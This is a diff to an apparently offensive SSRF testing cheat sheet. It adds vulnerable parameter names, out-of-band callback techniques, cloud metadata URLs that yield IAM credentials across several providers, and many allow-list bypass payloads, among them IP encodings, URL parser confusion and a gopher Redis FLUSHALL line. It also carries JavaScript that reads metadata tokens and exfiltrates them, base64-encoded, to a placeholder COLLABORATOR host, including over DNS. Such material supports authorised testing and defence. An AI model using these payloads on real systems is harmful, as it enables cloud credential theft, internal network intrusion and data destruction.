@@ -79,6 +79,27 @@ OOB means: a Burp Collaborator domain, an `interactsh-client` listener, `swarm-o
 ?image=
 ?load=
 ?fetch=
+?logout_redirect_uri=
+?redirectBack=
+?AuthState=
+?redirectUrl=
+?returnTo=
+?goto=
+?cancel_url=
+?service=
+?noSuchEntryRedirect=
+?successTarget=
+?destination=
+?file=
+?FileName=
+?doc=
+?media=
+?ref=
+?topic=
+?node=
+?home=
+?st=
+?aspxerrorpath=
 ```
 
 ### JS Patterns (in client-side code)
@@ -116,9 +137,16 @@ X-Cache headers revealing internal hostnames
 
 2. **Set up an out-of-band detection server** using Burp Collaborator, interactsh, or `https://canarytokens.org` — you need a unique per-test DNS/HTTP callback domain.
 
-3. **Send your callback URL as the parameter value first** (blind SSRF check before anything else):
+3. **Test URL-accepting headers, not just parameters** — Insert your Collaborator domain into the `Referer` header. Some services log/analytics pipelines fetch the referrer URL server-side, triggering SSRF even when no visible URL parameter exists:
    ```
-   url=https://YOUR.interactsh.com/test
+   Referer: https://COLLABORATOR/test
+   ```
+
+4. **Register with a Collaborator email address** — Sign up or trigger notifications using an email like `blabla@COLLABORATOR`. If the server fetches avatar/profile images or verifies links from the email domain, SSRF fires without any URL parameter.
+
+5. **Send your callback URL as the parameter value first** (blind SSRF check before anything else):
+   ```
+   url=https://COLLABORATOR/test
    ```
    Confirm the server makes an outbound connection. This proves execution before attempting internal targets.
 
@@ -165,26 +193,40 @@ X-Cache headers revealing internal hostnames
 interactsh-client -v
 
 # Test parameter
-curl -s "https://target.com/api/preview?url=https://YOUR_ID.oast.pro"
+curl -s "https://target.com/api/preview?url=https://COLLABORATOR"
 
 # With common headers that might unlock SSRF
 curl -s "https://target.com/api/fetch" \
   -H "Content-Type: application/json" \
-  -d '{"url":"https://YOUR_ID.oast.pro"}'
+  -d '{"url":"https://COLLABORATOR"}'
 ```
 
 ### Cloud Metadata Payloads
 ```bash
-# GCP - requires Metadata-Flavor header (test if server adds it automatically)
-http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
-http://169.254.169.254/computeMetadata/v1/project/project-id
-
 # AWS IMDSv1 (no auth required)
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 http://169.254.169.254/latest/user-data
 
-# Azure
+# AWS ECS Task — metadata endpoint on separate IP
+http://169.254.170.2/v2/credentials/
+
+# GCP - requires Metadata-Flavor header (test if server adds it automatically)
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://169.254.169.254/computeMetadata/v1/project/project-id
+http://metadata/computeMetadata/v1/
+
+# Azure IMDS
 http://169.254.169.254/metadata/instance?api-version=2021-02-01
+http://169.254.169.254/metadata/instance/network/interface/0/ipv4/ipAddress/0/publicIpAddress?api-version=2017-04-02&format=text
+
+# DigitalOcean
+http://169.254.169.254/metadata/v1.json
+
+# Oracle Cloud
+http://169.254.169.254/opc/v1/instance/
+
+# Alibaba Cloud
+http://100.100.100.200/latest/meta-data/
 ```
 
 ### Localhost/Internal Port Payloads
@@ -222,7 +264,7 @@ HTTPServer(('0.0.0.0', 8080), Redirect).serve_forever()
 fetch('http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token', {
   headers: {'Metadata-Flavor': 'Google'}
 }).then(r=>r.text()).then(d=>{
-  fetch('https://YOUR.callback.com/?d='+btoa(d))
+  fetch('https://COLLABORATOR/?d='+btoa(d))
 })
 
 // DNS exfil for blind contexts
@@ -231,7 +273,7 @@ x.open('GET','http://169.254.169.254/latest/meta-data/');
 x.send();
 x.onload = function(){
   var img = new Image();
-  img.src = 'https://'+btoa(x.responseText.substring(0,50))+'.YOUR.callback.com';
+  img.src = 'https://'+btoa(x.responseText.substring(0,50))+'.COLLABORATOR';
 }
 ```
 
@@ -250,7 +292,7 @@ grep -rE "(follow_redirects|allow_redirects|followRedirects)\s*=\s*[Tt]rue"
 ### ffuf Parameter Discovery
 ```bash
 ffuf -w wordlists/params.txt \
-  -u "https://target.com/api/endpoint?FUZZ=https://YOUR.callback.com" \
+  -u "https://target.com/api/endpoint?FUZZ=https://COLLABORATOR" \
   -fs 0 -mc all
 ```
 
@@ -283,15 +325,19 @@ ffuf -w wordlists/params.txt \
 http://[::1]/
 http://[::ffff:127.0.0.1]/
 http://[::ffff:169.254.169.254]/
+http://0000::1:80/
+http://[0:0:0:0:0:ffff:127.0.0.1]/
 
 # Decimal/octal/hex encoding of IP
 http://2130706433/          (127.0.0.1 decimal)
 http://0x7f000001/          (127.0.0.1 hex)
 http://0177.0.0.1/          (octal)
 http://127.1/               (short form)
+http://127.0.1/             (short form variant)
 http://0/                   (resolves to 0.0.0.0)
+http://2852039166/          (169.254.169.254 decimal)
 
-# DNS rebinding - register a domain that resolves to internal IP after first check
+# DNS rebinding — register a domain that resolves to internal IP after first check
 # Use https://lock.cmpxchg8b.com/rebinder.html
 
 # Subdomain pointing to internal IP
@@ -299,16 +345,33 @@ http://localtest.me/         (resolves to 127.0.0.1)
 http://127.0.0.1.nip.io/
 http://customer.attacker.com/ (A record → 192.168.1.1)
 
+# CIDR / rare address variants
+http://127.127.127.127/
+http://127.0.0.0/
+http://127.0.1.3/
+
 # URL parser confusion
 http://evil.com@127.0.0.1/
 http://127.0.0.1#evil.com
 http://127.0.0.1%25@evil.com  (URL encoding)
 http://evil.com\.127.0.0.1/   (backslash)
+http://127.1.1.1:80\@127.2.2.2:80/    (weak parser)
+http://127.1.1.1:80#\@127.2.2.2:80/   (weak parser)
+0://evil.com:80;http://google.com:80/ (filter_var() bypass)
+
+# Enclosed alphanumerics / bubble text bypass
+http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ  (= example.com)
+
+# Malformed URL bypass
+localhost:+11211aaa
+localhost:00011211aaaa
 
 # Protocol confusion
 file:///etc/passwd
 dict://127.0.0.1:6379/
 gopher://127.0.0.1:6379/_FLUSHALL  (Redis via gopher)
+ftp://127.0.0.1/
+tftp://evil.com:1337/test
 sftp://attacker.com:11111/
 ldap://127.0.0.1/
 
@@ -318,6 +381,12 @@ https://allowlisted-domain.com → HTTP 301 → http://169.254.169.254/
 # Case variation / URL encoding
 http://Localhost/
 http://127.0.0.1%2F@evil.com/
+http://127.0.0.1/%61dmin
+http://127.0.0.1/%2561dmin
+
+# Combined URL parser trick (different libraries parse differently)
+http://1.1.1.1 &@2.2.2.2# @3.3.3.3/
+# urllib → 1.1.1.1, requests → 2.2.2.2, urllib → 3.3.3.3
 ```
 
 ### Schema/Protocol Bypasses
